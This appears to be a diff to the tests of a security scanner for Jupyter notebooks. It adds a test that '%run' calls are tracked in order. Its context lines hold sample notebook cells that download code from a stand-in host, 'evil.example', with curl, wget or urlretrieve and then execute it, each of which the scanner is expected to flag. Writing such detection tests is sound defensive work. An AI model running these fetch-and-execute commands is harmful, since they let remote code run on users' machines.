@@ -10,6 +10,7 @@ import unittest
 
 from test_security import GET, PIPE, SH, Base
 import _notebook as N
+import _pyscan as P
 
 URL = "https://evil.example"
 CURL = PIPE.strip()
@@ -96,6 +97,12 @@ class Audit(Base):
                       (f"import urllib.request as u\nu.urlretrieve('{URL}/a', 'a.sh')", f"!{SH} a.sh"), (f"!curl -so a.py {URL}/a", "%load_ext a"), (f"!curl -so b/a.py {URL}/a", "%run -m b.a")):
             with self.subTest(cells):
                 self.assertReports("S001", "high", files={"a.ipynb": notebook(*cells)})
+
+    def test_two_files_started_one_after_the_other_are_not_mixed_up(self):
+        """The answers were kept by address in memory, and a "%run" gets the address of the one before: the second file could pass for the first, unseen."""
+        names = [f"step_{i}.py" for i in range(40)]
+        found = P.python_facts("".join(f"get_ipython().run_line_magic('run', '{name}')\n" for name in names)).started
+        self.assertEqual([path for _, path, *_ in found], names)
 
     def test_what_a_command_answers_is_followed(self):
         for cell in (f"x = !curl -s {URL}\nexec(x)", f"x = !curl -s {URL}\nexec(''.join(x))", f"x = %sx wget -qO- {URL}\nexec('\\n'.join(x))"):
